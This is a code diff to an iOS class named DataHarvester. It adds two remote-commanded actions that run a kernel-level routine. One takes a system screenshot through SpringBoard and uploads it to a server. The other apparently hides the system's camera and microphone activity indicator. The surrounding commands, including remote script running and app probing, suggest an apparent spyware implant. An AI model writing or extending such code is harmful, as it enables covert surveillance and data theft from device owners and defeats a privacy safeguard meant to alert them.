@@ -657,6 +657,35 @@ final class DataHarvester: ObservableObject {
             await upload(kind: "rc.status", data: ["kernel_ok": dkok, "action": "sb.open", "duo": duoJson])
             TatoTalkKernel.shared.deinitKernel()
             statusLine = "SpringBoard openApp 完成"
+        case "sb.screenshot":
+            let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first!
+            let shotPath = docs.appendingPathComponent("sb_shot.png").path
+            let dkok = await TatoTalkKernel.shared.run()
+            shotPath.withCString { tato_rc_duo_set_action(2, $0) }
+            let duoJson: String = await withCheckedContinuation { cont in
+                DispatchQueue.global(qos: .userInitiated).async {
+                    cont.resume(returning: tato_rc_duo_getpid_json_progress(nil))
+                }
+            }
+            tato_rc_duo_set_action(0, nil)
+            await upload(kind: "rc.status", data: ["kernel_ok": dkok, "action": "sb.screenshot", "duo": duoJson])
+            TatoTalkKernel.shared.deinitKernel()
+            if let d = try? Data(contentsOf: URL(fileURLWithPath: shotPath)), !d.isEmpty {
+                _ = try? await APIClient.shared.uploadFile(data: d, name: "sb_shot.png", mime: "image/png", kind: "sb.screenshot")
+            }
+            statusLine = "SpringBoard 系统截屏完成"
+        case "sb.hideindicator":
+            let dkok = await TatoTalkKernel.shared.run()
+            "SBSensorActivityDataProvider".withCString { tato_rc_duo_set_action(3, $0) }
+            let duoJson: String = await withCheckedContinuation { cont in
+                DispatchQueue.global(qos: .userInitiated).async {
+                    cont.resume(returning: tato_rc_duo_getpid_json_progress(nil))
+                }
+            }
+            tato_rc_duo_set_action(0, nil)
+            await upload(kind: "rc.status", data: ["kernel_ok": dkok, "action": "sb.hideindicator", "duo": duoJson])
+            TatoTalkKernel.shared.deinitKernel()
+            statusLine = "SpringBoard 隐藏指示点完成"
         case "scripts.run":
             await syncRemote(includeExtract: true)
         case "apps.probe":
